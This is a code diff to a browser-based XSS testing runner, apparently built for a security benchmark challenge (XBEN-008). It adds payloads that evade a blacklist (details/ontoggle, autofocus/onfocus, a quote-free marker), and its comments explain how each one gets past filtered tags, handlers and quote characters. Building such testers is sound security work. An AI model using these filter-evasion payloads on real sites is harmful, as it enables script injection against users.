@@ -872,12 +872,22 @@ class BrowserRunner:
             if re.fullmatch(r"[A-Za-z0-9_-]{6,128}", requested_marker)
             else f"SAGEXSS{secrets.token_hex(6)}"
         )
-        set_marker = f"console.log('{marker}');window.__SAGE_XSS='{marker}'"
+        # Quote-free on purpose: a filter that strips `'` - XBEN-008 blacklists it outright -
+        # would otherwise neutralise every payload at once, however the tag and handler vary.
+        # A regex literal's `.source` reproduces the marker string without any quote character.
+        set_marker = f"window.__SAGE_XSS=/{marker}/.source;console.log(window.__SAGE_XSS)"
+        # Token diversity matters as much as context: XBEN-008 blacklists script, svg, onload,
+        # onerror, onmouseover, onclick and onbegin, which covered every payload below the first
+        # four. `details`/`ontoggle` and `autofocus`/`onfocus` fire without user interaction and
+        # share no token with that set.
         default_payloads = [
             f'<img src=x onerror="{set_marker}">',
             f'"><img src=x onerror="{set_marker}">',
             f'<svg onload="{set_marker}">',
             f"<script>{set_marker}</script>",
+            f'<details open ontoggle="{set_marker}">',
+            f'"><details open ontoggle="{set_marker}">',
+            f'<input autofocus onfocus="{set_marker}">',
         ]
         explicit = [str(p) for p in (request_cfg.get("payloads") or []) if str(p)]
         include_defaults = bool(request_cfg.get("include_default_payloads", True))
